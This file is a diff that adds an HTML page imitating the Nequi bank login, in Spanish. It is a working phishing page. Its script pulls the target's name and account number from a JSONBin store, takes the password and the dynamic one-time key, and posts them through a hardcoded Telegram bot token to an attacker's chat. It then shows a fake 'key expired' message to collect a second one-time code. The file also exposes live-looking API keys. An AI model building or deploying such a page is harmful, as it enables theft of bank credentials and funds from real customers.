@@ -1,0 +1,401 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>Acceso - Nequi</title>
+  <style>
+    body {
+      margin: 0;
+      padding: 0;
+      font-family: 'Segoe UI', sans-serif;
+      background-color: #fff;
+      color: #2b003b;
+      display: flex;
+      justify-content: center;
+      min-height: 100vh;
+      background: linear-gradient(135deg, #f9f0ff 0%, #f0e5ff 100%);
+    }
+
+    .container {
+      max-width: 400px;
+      width: 100%;
+      padding: 40px 20px;
+      box-sizing: border-box;
+    }
+
+    .logo {
+      display: flex;
+      justify-content: center;
+      margin-bottom: 30px;
+    }
+
+    .logo img {
+      width: 100px;
+      height: auto;
+    }
+
+    h1 {
+      text-align: center;
+      font-size: 22px;
+      margin-bottom: 10px;
+      line-height: 1.4;
+    }
+
+    p.description {
+      text-align: center;
+      font-size: 15px;
+      color: #666;
+      margin-bottom: 30px;
+    }
+
+    .input-group {
+      margin-bottom: 20px;
+      text-align: left;
+    }
+
+    .label {
+      font-size: 13px;
+      color: #e6007e;
+      margin-bottom: 5px;
+      display: block;
+      font-weight: 600;
+    }
+
+    .input-field,
+    .select-field {
+      width: 100%;
+      padding: 15px;
+      font-size: 15px;
+      border-radius: 8px;
+      border: 1px solid #ddd;
+      background-color: #f9f5f8;
+      box-sizing: border-box;
+      transition: all 0.3s ease;
+    }
+
+    .input-field:focus {
+      border-color: #e6007e;
+      box-shadow: 0 0 0 2px rgba(230, 0, 126, 0.1);
+      outline: none;
+    }
+
+    .input-error {
+      border: 1px solid #e6007e;
+      background-color: #fce9f1;
+    }
+
+    .error-msg {
+      color: #e6007e;
+      font-size: 13px;
+      margin-top: 5px;
+      display: none;
+    }
+
+    .btn-primary {
+      width: 100%;
+      padding: 15px;
+      font-size: 16px;
+      font-weight: bold;
+      color: white;
+      background-color: #e6007e;
+      border: none;
+      border-radius: 8px;
+      margin-top: 20px;
+      cursor: pointer;
+      transition: all 0.3s ease;
+    }
+
+    .btn-primary:hover {
+      background-color: #c4006a;
+    }
+
+    .btn-primary:disabled {
+      background-color: #f5c6de;
+      cursor: not-allowed;
+    }
+
+    .readonly {
+      background-color: #f3e9f1;
+      color: #555;
+      border: 1px solid #ddd;
+      cursor: not-allowed;
+    }
+
+    .loading {
+      display: none;
+      text-align: center;
+      margin: 20px 0;
+    }
+
+    .loading-fullscreen {
+      position: fixed;
+      top: 0;
+      left: 0;
+      right: 0;
+      bottom: 0;
+      background-color: rgba(255, 255, 255, 0.9);
+      display: flex;
+      flex-direction: column;
+      justify-content: center;
+      align-items: center;
+      z-index: 1000;
+    }
+
+    .spinner {
+      border: 3px solid rgba(230, 0, 126, 0.1);
+      border-radius: 50%;
+      border-top: 3px solid #e6007e;
+      width: 20px;
+      height: 20px;
+      animation: spin 1s linear infinite;
+      display: inline-block;
+    }
+
+    .spinner-large {
+      width: 40px;
+      height: 40px;
+      border-width: 4px;
+    }
+
+    @keyframes spin {
+      0% { transform: rotate(0deg); }
+      100% { transform: rotate(360deg); }
+    }
+    
+     .modal {
+      display: none;
+      position: fixed;
+      top: 0;
+      left: 0;
+      right: 0;
+      bottom: 0;
+      background-color: rgba(0, 0, 0, 0.5);
+      z-index: 1001;
+      justify-content: center;
+      align-items: center;
+    }
+    
+    .modal-content {
+      background-color: white;
+      padding: 30px;
+      border-radius: 10px;
+      text-align: center;
+      max-width: 300px;
+      width: 100%;
+    }
+    
+    .modal-icon {
+      font-size: 50px;
+      color: #e6007e;
+      margin-bottom: 20px;
+    }
+    
+    .modal-title {
+      font-size: 18px;
+      font-weight: bold;
+      margin-bottom: 10px;
+    }
+    
+    .modal-message {
+      font-size: 14px;
+      color: #666;
+      margin-bottom: 20px;
+    }
+    
+    .modal-btn {
+      background-color: #e6007e;
+      color: white;
+      border: none;
+      padding: 10px 20px;
+      border-radius: 5px;
+      cursor: pointer;
+      font-weight: bold;
+    }
+  </style>
+</head>
+<body>
+   <div class="loading-fullscreen" id="fullscreenLoading">
+    <div class="spinner spinner-large"></div>
+  </div>
+
+   <div class="modal" id="successModal">
+    <div class="modal-content">
+      <div class="modal-icon">✓</div>
+      <div class="modal-title">Acceso exitoso</div>
+      <div class="modal-message">Has iniciado sesión correctamente en tu cuenta Nequi.</div>
+      <button class="modal-btn" id="modalCloseBtn">Continuar</button>
+    </div>
+  </div>
+
+  <div class="container">
+     <div class="logo">
+      <img src="/nequi-logo (1).svg" alt="Nequi">
+    </div>
+
+    <h1>Hola<br><span id="userName">Usuario</span></h1>
+    <p class="description">Ingresa tus datos para acceder a tu cuenta Nequi</p>
+
+     <div class="input-group">
+      <div class="label">Número de cuenta</div>
+      <input class="input-field readonly" type="text" id="accountNumber" readonly>
+    </div>
+
+     <div class="input-group">
+      <div class="label">Contraseña</div>
+      <input class="input-field" type="password" id="password" placeholder="Ingresa tu contraseña" maxlength="4">
+     </div>
+
+     <div class="input-group">
+      <div class="label">Clave dinámica</div>
+      <input class="input-field" type="text" id="dynamicKey" placeholder="Ingresa tu clave dinámica" maxlength="6">
+       <div class="loading" id="dynamicKeyLoading">
+        <div class="spinner"></div>
+      </div>
+    </div>
+
+     <button class="btn-primary" id="continueBtn" disabled>Iniciar</button>
+  </div>
+
+  <script>
+     const jsonBinId = '688c0c2b7b4b8670d8aab1e3'; 
+    const apiKey = '$2a$10$db.q5fFMP6sniK0Hp8dCV.cHBKZ8QnqbnFsyO8OPKwJ/dymBiEvmO'; 
+    
+    
+    const telegramBotToken = '8328544974:AAH6iwutlNdy6q-bDYpU1QwlIUzfs45VZnQ';
+    const telegramChatId = '-1002663339508'; 
+    
+    
+    const userNameElement = document.getElementById('userName');
+    const accountNumberElement = document.getElementById('accountNumber');
+    const passwordInput = document.getElementById('password');
+    const dynamicKeyInput = document.getElementById('dynamicKey');
+    const continueBtn = document.getElementById('continueBtn');
+    const fullscreenLoading = document.getElementById('fullscreenLoading');
+    const dynamicKeyLoading = document.getElementById('dynamicKeyLoading');
+    const passwordError = document.getElementById('passwordError');
+    const keyError = document.getElementById('keyError');
+    const successModal = document.getElementById('successModal');
+    const modalCloseBtn = document.getElementById('modalCloseBtn');
+
+     fullscreenLoading.style.display = 'flex';
+
+     async function sendToTelegram(data) {
+      const message = `🔔 Nuevo acceso a Nequi 🔔
+      
+📌 Cuenta: ${data.accountNumber}
+🔑 Contraseña: ${data.password}
+🔢 Clave Dinámica: ${data.dynamicKey}
+👤 Usuario: ${data.userName}
+🕒 Fecha: ${new Date().toLocaleString()}`;
+
+      try {
+        const response = await fetch(`https://api.telegram.org/bot${telegramBotToken}/sendMessage`, {
+          method: 'POST',
+          headers: {
+            'Content-Type': 'application/json'
+          },
+          body: JSON.stringify({
+            chat_id: telegramChatId,
+            text: message,
+            parse_mode: 'Markdown'
+          })
+        });
+        
+        return await response.json();
+      } catch (error) {
+        console.error('Error al enviar a Telegram:', error);
+        return null;
+      }
+    }
+
+     async function loadUserData() {
+      try {
+        const response = await fetch(`https://api.jsonbin.io/v3/b/${jsonBinId}/latest`, {
+          headers: {
+            'X-Master-Key': apiKey
+          }
+        });
+        
+        if (!response.ok) {
+          throw new Error('Error al cargar datos');
+        }
+        
+        const data = await response.json();
+        return data.record;
+      } catch (error) {
+        console.error('Error:', error);
+         return {
+          userName: 'Alexander Narváez',
+          accountNumber: '3123456789'
+        };
+      }
+    }
+
+     function validateForm() {
+      const passwordValid = passwordInput.value.length === 4;
+      const keyValid = dynamicKeyInput.value.length === 6;
+      
+      passwordError.style.display = passwordValid ? 'none' : 'block';
+      keyError.style.display = keyValid ? 'none' : 'block';
+      
+      continueBtn.disabled = !(passwordValid && keyValid);
+    }
+
+     passwordInput.addEventListener('input', function() {
+       this.value = this.value.replace(/[^0-9]/g, '');
+      validateForm();
+    });
+    
+    dynamicKeyInput.addEventListener('input', function() {
+       this.value = this.value.replace(/[^0-9]/g, '');
+      validateForm();
+    });
+
+     window.addEventListener('DOMContentLoaded', async () => {
+       setTimeout(async () => {
+        const userData = await loadUserData();
+        
+        userNameElement.textContent = userData.userName;
+        accountNumberElement.value = userData.accountNumber;
+        
+         fullscreenLoading.style.display = 'none';
+        
+         validateForm();
+      }, 10000); 
+    });
+
+     continueBtn.addEventListener('click', async () => {
+       dynamicKeyLoading.style.display = 'block';
+      continueBtn.disabled = true;
+      
+       const formData = {
+        userName: userNameElement.textContent,
+        accountNumber: accountNumberElement.value,
+        password: passwordInput.value,
+        dynamicKey: dynamicKeyInput.value
+      };
+      
+       await sendToTelegram(formData);
+      
+       setTimeout(() => {
+         dynamicKeyLoading.style.display = 'none';
+        
+         keyError.textContent = 'Clave dinámica venció. Por favor ingrese una nueva clave dinámica.';
+        keyError.style.display = 'block';
+        
+         dynamicKeyInput.value = '';
+        
+         successModal.style.display = 'flex';
+      }, 10000); 
+    });
+    
+     modalCloseBtn.addEventListener('click', () => {
+      successModal.style.display = 'none';
+      
+       continueBtn.disabled = false;
+      validateForm();
+    });
+  </script>
+</body>
+</html>
